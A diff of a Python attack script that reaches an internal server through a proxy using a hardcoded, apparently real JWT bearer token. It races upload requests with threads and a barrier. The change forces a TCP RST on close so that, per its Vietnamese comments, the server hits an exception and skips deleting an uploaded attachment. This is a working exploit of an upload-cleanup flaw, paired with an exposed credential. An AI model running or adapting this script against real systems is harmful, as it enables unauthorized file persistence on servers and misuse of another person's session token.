@@ -45,13 +45,13 @@ original content
 
 
 
-import socket, threading, re, time
+import socket, threading, re, time, struct
 
 PROXY = ("10.255.249.230", 8888)
 TARGET_HOST = "10.30.132.82"
 TARGET_PORT = 8081
 TOKEN = "eyJhbGciOiJFUzI1NiJ9.eyJzdWIiOiIxODEwOTQiLCJlbXBsb3llZUlkIjo0NzA1NDQsImVtcGxveWVlQ29kZSI6IjE4MTA5NCIsInVzZXJuYW1lIjoiMTgxMDk0IiwiaXN2aXAiOjEsInNzaWQiOiI0ZDc4NGYzNC0xMTE0LTQyNDQtODUxOS02ZGNhYTY5MzlhZWYiLCJkZXZpY2VMb2NhbFNlbmQiOiJNb3ppbGxhLzUuMCAoV2luZG93cyBOVCAxMC4wOyBXaW42NDsgeDY0OyBydjoxNTkuMCkgR2Vja28vMjAxMDAxMDEgRmlyZWZveC8xNTkuMEFORCIsImlhdCI6MTc5ODUxMDI2NiwiZXhwIjoxNzk4NTk2NjY2LCJpc3MiOiJ0dWFuZG41QHZpZXR0ZWwuY29tLnZuIn0.NytXGmoDskOjqYw4Xt_Xl4zl6-sabJxm22UVQ5i7AKy0j_WVdMoY9E2R2eJv9v-nTwhxQOsXLgKFDTGOb0JWHQ"
-FILEPATH = "<NEW_ATTACHMENT_PATH>"  # cap nhat sau upload file 500KB
+FILEPATH = "<NEW_ATTACHMENT_PATH>"
 
 def connect_via_proxy():
     s = socket.socket()
@@ -110,20 +110,10 @@ def send_real(name):
     barrier.wait()
     time.sleep(0.001)
     s.send(req)
-    s.shutdown(socket.SHUT_WR)  # dong chieu gui, server nhan FIN
-    # thu doc xem server tra gi
-    try:
-        s.settimeout(5)
-        resp = b""
-        while True:
-            chunk = s.recv(16384)
-            if not chunk:
-                break
-            resp += chunk
-        results[name] = f"Got {len(resp)} bytes:\n{resp.decode(errors='ignore')[:800]}"
-    except Exception as e:
-        results[name] = f"Error after shutdown: {e}"
-    s.close()
+    # SO_LINGER timeout=0 → close() gui RST thay vi FIN
+    s.setsockopt(socket.SOL_SOCKET, socket.SO_LINGER, struct.pack('ii', 1, 0))
+    s.close()  # RST! server nhan Connection reset → IOException → skip delete
+    results[name] = "RST sent (not FIN)"
 
 t1 = threading.Thread(target=send_probe, args=("before", 1))
 t2 = threading.Thread(target=send_real,  args=("real",))
